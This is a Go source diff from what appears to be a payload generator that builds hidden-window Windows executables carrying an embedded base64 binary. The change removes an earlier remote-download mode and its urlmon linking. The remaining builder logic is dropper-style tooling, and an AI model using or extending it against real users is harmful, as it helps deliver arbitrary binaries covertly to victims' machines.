@@ -10,19 +10,17 @@ import (
 
 const (
 	binConfigMagic  = "BRWD"
-	binModeDownload = 0x01
 	binModeEmbedded = 0x02
 )
 
 type binConfig struct {
-	mode        byte
-	downloadURL string
-	embedData   []byte
+	mode      byte
+	embedData []byte
 }
 
 func generateBIN(cfg Config) ([]byte, error) {
-	if cfg.Server == "" && cfg.Embed == "" {
-		return nil, fmt.Errorf("--server or --embed is required for BIN payloads")
+	if cfg.Embed == "" {
+		return nil, fmt.Errorf("--embed is required for BIN payloads; unverifiable download mode is disabled")
 	}
 
 	template, err := getEXETemplate()
@@ -30,18 +28,11 @@ func generateBIN(cfg Config) ([]byte, error) {
 		return nil, fmt.Errorf("load EXE template: %w", err)
 	}
 
-	bc := binConfig{}
-	if cfg.Embed != "" {
-		b64, err := loadEmbeddedBinary(cfg.Embed)
-		if err != nil {
-			return nil, err
-		}
-		bc.mode = binModeEmbedded
-		bc.embedData = []byte(b64)
-	} else {
-		bc.mode = binModeDownload
-		bc.downloadURL = downloadURL(cfg)
+	b64, err := loadEmbeddedBinary(cfg.Embed)
+	if err != nil {
+		return nil, err
 	}
+	bc := binConfig{mode: binModeEmbedded, embedData: []byte(b64)}
 
 	payload := append([]byte{}, template...)
 	configBlock := buildBINConfig(bc)
@@ -55,14 +46,7 @@ func buildBINConfig(dc binConfig) []byte {
 	buf = append(buf, binConfigMagic...)
 	buf = append(buf, dc.mode)
 
-	switch dc.mode {
-	case binModeDownload:
-		urlBytes := []byte(dc.downloadURL)
-		lenBuf := make([]byte, 2)
-		binary.LittleEndian.PutUint16(lenBuf, uint16(len(urlBytes)))
-		buf = append(buf, lenBuf...)
-		buf = append(buf, urlBytes...)
-	case binModeEmbedded:
+	if dc.mode == binModeEmbedded {
 		lenBuf := make([]byte, 4)
 		binary.LittleEndian.PutUint32(lenBuf, uint32(len(dc.embedData)))
 		buf = append(buf, lenBuf...)
@@ -98,7 +82,7 @@ func getEXETemplate() ([]byte, error) {
 	}
 
 	cmd := exec.Command(mingw, "-s", "-O2", "-mwindows",
-		"-o", outFile, cFile, "-lurlmon", "-lkernel32")
+		"-o", outFile, cFile, "-lkernel32")
 	if out, err := cmd.CombinedOutput(); err != nil {
 		return nil, fmt.Errorf("compile EXE template: %w\n%s", err, string(out))
 	}
